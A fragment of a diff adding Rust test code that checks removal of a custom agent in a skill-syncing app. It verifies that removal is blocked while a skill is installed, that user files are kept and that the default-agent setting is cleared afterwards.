+        let id = agents.iter().find(|agent| agent.custom).unwrap().id.clone();
+        let skill = home.add_skill("a", "text");
+        let skill_id = format!("{:x}", simple_hash(&skill));
+        db().unwrap()
+            .execute(
+                "INSERT INTO settings(key, value) VALUES ('default_agent_id', ?1)",
+                [&id],
+            )
+            .unwrap();
+        sync_skill(skill, vec![id.clone()], "copy".into()).unwrap();
+        assert!(remove_custom_agent(id.clone()).is_err());
+
+        uninstall_skill(id.clone(), skill_id).unwrap();
+        fs::write(folder.join("mine.txt"), "keep").unwrap();
+        let agents = remove_custom_agent(id.clone()).unwrap();
+        assert!(agents.iter().all(|agent| !agent.custom));
+        assert!(folder.join("mine.txt").is_file());
+        let defaults: i64 = db()
+            .unwrap()
+            .query_row(
+                "SELECT COUNT(*) FROM settings WHERE key='default_agent_id'",
+                [],
+                |row| row.get(0),
+            )
+            .unwrap();
+        assert_eq!(defaults, 0);
+        assert!(remove_custom_agent(id).is_err());
+        assert!(remove_custom_agent("claude".into()).is_err());
     }
 }
